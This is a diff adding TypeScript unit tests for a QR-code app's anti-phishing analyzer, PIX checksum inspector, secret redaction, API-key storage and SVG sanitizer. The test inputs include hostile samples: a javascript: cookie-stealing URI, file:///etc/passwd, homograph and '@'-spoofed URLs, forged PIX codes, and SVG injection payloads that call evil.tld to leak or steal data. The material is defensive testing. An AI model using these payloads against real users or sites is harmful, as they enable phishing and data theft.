@@ -35,7 +35,17 @@ import {
   renderBusinessCardSvg,
   sanitizeCsvCell,
   formatHistoryCsv,
+  analyzePayloadSecurity,
 } from './qrProtocols.ts';
+import {
+  getGeminiApiKey,
+  setGeminiApiKey,
+  clearGeminiApiKey,
+  getGeminiKeyStorageMode,
+  hasGeminiApiKey,
+  redactSensitivePayload,
+  QR_AI,
+} from './aiHelper.ts';
 
 function rasterizeQrMatrixToRgba(
   qr: QRMatrix,
@@ -468,3 +478,291 @@ test('Regression: isSafeUrlScheme allowlist and sanitizeSvg / Engine hardening',
   assert.ok(yellowCard.includes('fill="#F4F4EF"'));
   assert.ok(yellowCard.includes('clip-path="url(#card-left-clip)"'));
 });
+
+test('Anti-Phishing Shield (analyzePayloadSecurity): URLs, Punycode xn--, @ spoofing, HTTP+IP, shorteners, and .apk', () => {
+  // 1. Safe HTTPS URL
+  const safeRes = analyzePayloadSecurity('https://qrpro.studio/catalogo');
+  assert.equal(safeRes.riskLevel, 'safe');
+  assert.equal(safeRes.hostname, 'qrpro.studio');
+  assert.ok(safeRes.signals.every((s) => s.level === 'info'));
+
+  // 2. Dangerous URI schemes
+  for (const unsafeUri of [
+    'javascript:alert(document.cookie)',
+    'data:text/html,<script>evil()</script>',
+    'vbscript:msgbox(1)',
+    'file:///etc/passwd',
+    'intent://scan/#Intent;scheme=zxing;end',
+  ]) {
+    const schemeRes = analyzePayloadSecurity(unsafeUri);
+    assert.equal(schemeRes.riskLevel, 'danger', `Expected danger for ${unsafeUri}`);
+    assert.ok(schemeRes.signals.some((s) => s.code === 'DANGEROUS_SCHEME'));
+  }
+
+  // 3. IDN Homograph / Punycode (xn--) and Cyrillic lookalike domain
+  const punyRes = analyzePayloadSecurity('https://xn--bnco-ooa.com.br/acesso');
+  assert.equal(punyRes.riskLevel, 'danger');
+  assert.equal(punyRes.hostname, 'xn--bnco-ooa.com.br');
+  assert.ok(punyRes.signals.some((s) => s.code === 'IDN_PUNYCODE_HOMOGRAPH'));
+
+  const cyrillicRes = analyzePayloadSecurity('https://аpple.com/login'); // 'а' cirílico U+0430
+  assert.equal(cyrillicRes.riskLevel, 'danger');
+  assert.ok(cyrillicRes.hostname?.startsWith('xn--'));
+  assert.ok(cyrillicRes.signals.some((s) => s.code === 'IDN_PUNYCODE_HOMOGRAPH'));
+
+  // 4. Disguised credential authority with '@'
+  const spoofAtRes = analyzePayloadSecurity('https://banco.com.br@evil-phish.org/seguranca');
+  assert.equal(spoofAtRes.riskLevel, 'danger');
+  assert.equal(spoofAtRes.hostname, 'evil-phish.org');
+  assert.ok(spoofAtRes.signals.some((s) => s.code === 'URL_CREDENTIAL_SPOOFING'));
+
+  // 5. Insecure HTTP + Literal IPv4
+  const httpIpRes = analyzePayloadSecurity('http://192.168.15.20/router');
+  assert.equal(httpIpRes.riskLevel, 'caution');
+  assert.equal(httpIpRes.hostname, '192.168.15.20');
+  assert.ok(httpIpRes.signals.some((s) => s.code === 'INSECURE_HTTP'));
+  assert.ok(httpIpRes.signals.some((s) => s.code === 'URL_IP_LITERAL'));
+
+  // 6. Known URL shorteners
+  const shortRes = analyzePayloadSecurity('https://bit.ly/oferta-relampago');
+  assert.equal(shortRes.riskLevel, 'caution');
+  assert.equal(shortRes.hostname, 'bit.ly');
+  assert.ok(shortRes.signals.some((s) => s.code === 'URL_SHORTENER'));
+
+  const brShortRes = analyzePayloadSecurity('https://www.encurtador.com.br/abc123');
+  assert.equal(brShortRes.riskLevel, 'caution');
+  assert.ok(brShortRes.signals.some((s) => s.code === 'URL_SHORTENER'));
+
+  // 7. Excessive subdomains (>= 5 levels)
+  const deepSubRes = analyzePayloadSecurity('https://login.seguro.app.cliente.evil.com/auth');
+  assert.equal(deepSubRes.riskLevel, 'caution');
+  assert.ok(deepSubRes.signals.some((s) => s.code === 'EXCESSIVE_SUBDOMAINS'));
+
+  // 8. Direct executable download (.apk / .exe / .ps1)
+  const apkRes = analyzePayloadSecurity('https://cdn.atualizacao-segura.net/modulos/seguranca.apk');
+  assert.equal(apkRes.riskLevel, 'danger');
+  assert.ok(apkRes.signals.some((s) => s.code === 'EXECUTABLE_DOWNLOAD'));
+});
+
+test('Anti-Phishing Shield (analyzePayloadSecurity): PIX CRC16 Inspector (valid, dynamic, tampered) and Wi-Fi security', () => {
+  // 1. Valid static PIX
+  const validPix = buildPix({
+    key: 'financeiro@qrpro.studio',
+    name: 'Ramon Cavalcanti',
+    city: 'Recife',
+    amount: '249,90',
+    txid: 'PEDIDO2026',
+  });
+  const pixSafeReport = analyzePayloadSecurity(validPix);
+  assert.equal(pixSafeReport.riskLevel, 'safe');
+  if (!pixSafeReport.pixInspection) throw new Error('Expected pixInspection on valid PIX');
+  assert.equal(pixSafeReport.pixInspection.gui, 'BR.GOV.BCB.PIX');
+  assert.equal(pixSafeReport.pixInspection.key, 'financeiro@qrpro.studio');
+  assert.equal(pixSafeReport.pixInspection.merchantName, 'RAMON CAVALCANTI');
+  assert.equal(pixSafeReport.pixInspection.merchantCity, 'RECIFE');
+  assert.equal(pixSafeReport.pixInspection.amount, '249.90');
+  assert.equal(pixSafeReport.pixInspection.txid, 'PEDIDO2026');
+  assert.equal(pixSafeReport.pixInspection.crcValid, true);
+  assert.equal(pixSafeReport.pixInspection.crcProvided, pixSafeReport.pixInspection.crcExpected);
+  assert.equal(pixSafeReport.pixInspection.isDynamic, false);
+  assert.ok(pixSafeReport.signals.some((s) => s.code === 'PIX_CRC_VALID' && s.level === 'info'));
+
+  // 2. Valid dynamic PIX (subtag 25 URL inside Tag 26)
+  const dynMai = '0014br.gov.bcb.pix2534pix.exemplo.com.br/qr/v2/987654321';
+  const dynBody =
+    `00020101021226${String(dynMai.length).padStart(2, '0')}${dynMai}` +
+    '5204000053039865802BR5912LOJA OFICIAL6006RECIFE62070503***6304';
+  const dynPix = dynBody + crc16(dynBody);
+  const dynReport = analyzePayloadSecurity(dynPix);
+  assert.equal(dynReport.riskLevel, 'safe');
+  if (!dynReport.pixInspection) throw new Error('Expected pixInspection on dynamic PIX');
+  assert.equal(dynReport.pixInspection.isDynamic, true);
+  assert.equal(dynReport.pixInspection.crcValid, true);
+  assert.equal(dynReport.pixInspection.key, 'pix.exemplo.com.br/qr/v2/987654321');
+
+  // 3. Tampered PIX (amount modified without updating CRC16)
+  const tamperedPix = validPix.replace('5406249.90', '5406999.90');
+  const tamperedReport = analyzePayloadSecurity(tamperedPix);
+  assert.equal(tamperedReport.riskLevel, 'danger');
+  if (!tamperedReport.pixInspection) throw new Error('Expected pixInspection on tampered PIX');
+  assert.equal(tamperedReport.pixInspection.crcValid, false);
+  assert.notEqual(
+    tamperedReport.pixInspection.crcProvided,
+    tamperedReport.pixInspection.crcExpected
+  );
+  assert.ok(
+    tamperedReport.signals.some(
+      (s) =>
+        s.level === 'danger' &&
+        s.title.includes('Código PIX adulterado ou corrompido — checksum CRC16 inválido')
+    )
+  );
+
+  // 4. Forged PIX GUI even with recalculated CRC16
+  const forgedBody =
+    '00020126400014FAKE.GOLPE.PIX0118golpe@malicioso.br5204000053039865802BR5905TESTE6006BRASIL62070503***6304';
+  const forgedPix = forgedBody + crc16(forgedBody);
+  const forgedReport = analyzePayloadSecurity(forgedPix);
+  assert.equal(forgedReport.riskLevel, 'danger');
+  assert.ok(forgedReport.signals.some((s) => s.code === 'PIX_GUI_INVALID' && s.level === 'danger'));
+
+  // 5. Wi-Fi open (nopass), WEP, and WPA
+  const wifiOpen = analyzePayloadSecurity(
+    buildWifi({ ssid: 'Aeroporto_Free', encryption: 'nopass' })
+  );
+  assert.equal(wifiOpen.riskLevel, 'caution');
+  assert.ok(wifiOpen.signals.some((s) => s.code === 'WIFI_OPEN_NETWORK'));
+
+  const wifiWep = analyzePayloadSecurity(
+    buildWifi({ ssid: 'Router_Antigo', password: '12345', encryption: 'WEP' })
+  );
+  assert.equal(wifiWep.riskLevel, 'caution');
+  assert.ok(wifiWep.signals.some((s) => s.code === 'WIFI_WEAK_WEP'));
+
+  const wifiWpa = analyzePayloadSecurity(
+    buildWifi({ ssid: 'Studio_5G', password: 'Strong#Pass2026', encryption: 'WPA' })
+  );
+  assert.equal(wifiWpa.riskLevel, 'safe');
+});
+
+test('AI Helper privacy: redactSensitivePayload masks Wi-Fi passwords and URL tokens; storage defaults to session', () => {
+  // 1. Wi-Fi password masking (including escaped semicolons)
+  const wifiSecret = 'WIFI:T:WPA;S:Studio_Pro;P:Minha\\;SenhaSuperSecreta99;H:false;;';
+  const redWifi = redactSensitivePayload(wifiSecret);
+  assert.equal(redWifi.hadSecrets, true);
+  assert.equal(redWifi.redacted, 'WIFI:T:WPA;S:Studio_Pro;P:[SENHA OCULTADA];H:false;;');
+  assert.ok(!redWifi.redacted.includes('SenhaSuperSecreta99'));
+
+  // 2. URL query/fragment secrets & Basic Auth masking
+  const secretUrl =
+    'https://admin: RootPass!@painel.empresa.com/callback?user=ramon&token=eyJhbGciOiJIUzI1NiJ9&api_key=sk_live_987654&password=abc123#secret=whsec_555'.replace(
+      'admin: ',
+      'admin:'
+    );
+  const redUrl = redactSensitivePayload(secretUrl);
+  assert.equal(redUrl.hadSecrets, true);
+  assert.ok(redUrl.redacted.includes('admin:[SENHA OCULTADA]@painel.empresa.com'));
+  assert.ok(redUrl.redacted.includes('user=ramon'));
+  assert.ok(redUrl.redacted.includes('token=[OCULTADO]'));
+  assert.ok(redUrl.redacted.includes('api_key=[OCULTADO]'));
+  assert.ok(redUrl.redacted.includes('password=[OCULTADO]'));
+  assert.ok(redUrl.redacted.includes('#secret=[OCULTADO]'));
+  assert.ok(!redUrl.redacted.includes('eyJhbGciOiJIUzI1NiJ9'));
+  assert.ok(!redUrl.redacted.includes('sk_live_987654'));
+
+  // 3. Safe public URL without secrets remains untouched
+  const publicUrl = 'https://qrpro.studio/cardapio?mesa=08&idioma=pt-BR';
+  const redPublic = redactSensitivePayload(publicUrl);
+  assert.equal(redPublic.hadSecrets, false);
+  assert.equal(redPublic.redacted, publicUrl);
+
+  // 4. Session vs Local storage isolation
+  const makeMemoryStorage = (): Storage => {
+    const map = new Map<string, string>();
+    return {
+      get length() {
+        return map.size;
+      },
+      clear: () => map.clear(),
+      getItem: (k: string) => (map.has(k) ? map.get(k)! : null),
+      key: (idx: number) => Array.from(map.keys())[idx] ?? null,
+      removeItem: (k: string) => {
+        map.delete(k);
+      },
+      setItem: (k: string, v: string) => {
+        map.set(k, String(v));
+      },
+    };
+  };
+
+  const origSession = Object.getOwnPropertyDescriptor(globalThis, 'sessionStorage');
+  const origLocal = Object.getOwnPropertyDescriptor(globalThis, 'localStorage');
+  const mockSession = makeMemoryStorage();
+  const mockLocal = makeMemoryStorage();
+
+  Object.defineProperty(globalThis, 'sessionStorage', {
+    value: mockSession,
+    configurable: true,
+    writable: true,
+  });
+  Object.defineProperty(globalThis, 'localStorage', {
+    value: mockLocal,
+    configurable: true,
+    writable: true,
+  });
+
+  try {
+    clearGeminiApiKey();
+    assert.equal(hasGeminiApiKey(), false);
+    assert.equal(getGeminiKeyStorageMode(), 'session');
+
+    // Default save (no mode argument) -> goes to sessionStorage only
+    setGeminiApiKey('  AIzaSySessionDefaultKey  ');
+    assert.equal(getGeminiApiKey(), 'AIzaSySessionDefaultKey');
+    assert.equal(getGeminiKeyStorageMode(), 'session');
+    assert.equal(mockSession.getItem('qrpro-gemini-key-session'), 'AIzaSySessionDefaultKey');
+    assert.equal(mockLocal.getItem('qrpro-gemini-key'), null);
+
+    // Explicit 'local' mode -> moves to localStorage and clears sessionStorage
+    setGeminiApiKey('AIzaSyPersistentLocalKey', 'local');
+    assert.equal(getGeminiApiKey(), 'AIzaSyPersistentLocalKey');
+    assert.equal(getGeminiKeyStorageMode(), 'local');
+    assert.equal(mockLocal.getItem('qrpro-gemini-key'), 'AIzaSyPersistentLocalKey');
+    assert.equal(mockSession.getItem('qrpro-gemini-key-session'), null);
+
+    // Priority: sessionStorage wins over localStorage if both exist
+    mockSession.setItem('qrpro-gemini-key-session', 'AIzaSyPrioritySession');
+    assert.equal(getGeminiApiKey(), 'AIzaSyPrioritySession');
+    assert.equal(QR_AI.getStorageMode(), 'session');
+
+    // clearGeminiApiKey wipes both storages
+    clearGeminiApiKey();
+    assert.equal(hasGeminiApiKey(), false);
+    assert.equal(getGeminiApiKey(), '');
+    assert.equal(mockSession.getItem('qrpro-gemini-key-session'), null);
+    assert.equal(mockLocal.getItem('qrpro-gemini-key'), null);
+  } finally {
+    if (origSession) Object.defineProperty(globalThis, 'sessionStorage', origSession);
+    else delete (globalThis as Record<string, unknown>).sessionStorage;
+    if (origLocal) Object.defineProperty(globalThis, 'localStorage', origLocal);
+    else delete (globalThis as Record<string, unknown>).localStorage;
+  }
+});
+
+test('SVG Sanitizer Hardening: blocks inline style url()/@import/expression(), formaction, foreignObject, and external hrefs', () => {
+  const maliciousSvg = [
+    '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100">',
+    '<rect width="50" height="50" style="fill:#0C0C0C;opacity:0.95"/>',
+    '<rect width="10" height="10" style="background: url(https://evil.tld/leak)"/>',
+    '<rect width="10" height="10" style="width: expression(alert(1))"/>',
+    '<rect width="10" height="10" style="@import \'https://evil.tld/pwn.css\'"/>',
+    '<button formaction="https://evil.tld/steal">Click</button>',
+    '<g formaction="https://evil.tld/steal" onclick="evil()">',
+    '<foreignObject width="100" height="100"><iframe src="https://evil.tld"></iframe></foreignObject>',
+    '<embed src="https://evil.tld/flash.swf"/>',
+    '<object data="https://evil.tld/obj"></object>',
+    '<image href="https://evil.tld/remote.png" xlink:href="https://evil.tld/remote2.png" x="0" y="0" width="20" height="20"/>',
+    '<image href="data:image/png;base64,iVBORw0KGgo=" x="10" y="10" width="20" height="20"/>',
+    '<use href="#safe-local-id"/>',
+    '<use href="data:image/png;base64,iVBORw0KGgo="/>',
+    '</g></svg>',
+  ].join('');
+
+  const sanitized = sanitizeSvg(maliciousSvg);
+  assert.ok(sanitized.includes('style="fill:#0C0C0C;opacity:0.95"'));
+  assert.ok(!sanitized.includes('url('));
+  assert.ok(!sanitized.includes('expression('));
+  assert.ok(!sanitized.includes('@import'));
+  assert.ok(!sanitized.includes('formaction'));
+  assert.ok(!sanitized.includes('onclick'));
+  assert.ok(!sanitized.includes('<foreignObject'));
+  assert.ok(!sanitized.includes('<iframe'));
+  assert.ok(!sanitized.includes('<embed'));
+  assert.ok(!sanitized.includes('<object'));
+  assert.ok(!sanitized.includes('<button'));
+  assert.ok(!sanitized.includes('evil.tld'));
+  assert.ok(sanitized.includes('href="data:image/png;base64,iVBORw0KGgo="'));
+  assert.ok(sanitized.includes('href="#safe-local-id"'));
+  assert.ok(!sanitized.includes('<use href="data:'));
+});
+
